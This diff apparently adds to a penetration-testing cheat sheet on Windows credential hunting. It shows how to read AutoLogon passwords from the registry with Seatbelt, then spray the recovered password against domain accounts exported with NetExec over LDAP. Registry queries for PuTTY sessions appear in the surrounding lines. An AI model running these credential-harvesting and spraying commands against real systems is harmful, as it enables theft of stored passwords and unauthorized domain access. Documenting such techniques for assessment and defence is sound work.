@@ -82,6 +82,30 @@ reg query "HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlo
 ```
 - Look for `DefaultUserName` and `DefaultPassword`
 
+Seatbelt also exposed the AutoLogon values in its `WindowsAutoLogon` output:
+
+```powershell
+.\Seatbelt.exe -group=all
+```
+
+```text
+====== WindowsAutoLogon ======
+DefaultDomainName : DOMAIN
+DefaultUserName   : DOMAIN\STORED_USER
+DefaultPassword   : STORED_PASSWORD
+```
+
+In the observed path, the stored username differed from the account that owned the password. The operator exported domain usernames with NetExec, then validated the recovered password against candidate accounts:
+
+```bash
+nxc ldap DC_IP -u KNOWN_USER -p 'KNOWN_PASSWORD' --users-export output.txt
+nxc ldap DC_IP -u CANDIDATE_USERS_FILE -p 'STORED_PASSWORD' -t 1
+```
+
+```text
+LDAP  DC_IP  389  DC  [+] DOMAIN\VALID_USER:STORED_PASSWORD
+```
+
 ## PuTTY Saved Sessions (Registry)
 ```powershell
 reg query HKEY_CURRENT_USER\SOFTWARE\SimonTatham\PuTTY\Sessions
